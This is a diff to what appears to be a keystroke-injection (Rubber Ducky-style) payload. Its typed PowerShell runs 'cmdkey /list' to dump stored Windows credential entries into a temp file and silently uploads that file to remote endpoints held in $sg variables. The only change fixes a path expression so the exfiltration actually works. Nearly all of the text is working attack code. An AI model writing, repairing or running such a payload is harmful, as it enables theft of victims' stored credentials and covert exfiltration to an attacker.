@@ -14,5 +14,5 @@ STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};cmdkey /list|Out-File
-STRING  $env:TEMP\c.txt -Encoding utf8;UD $env:TEMP+'\c.txt'"
+STRING  $env:TEMP\c.txt -Encoding utf8;UD ($env:TEMP+'\c.txt')"
 ENTER
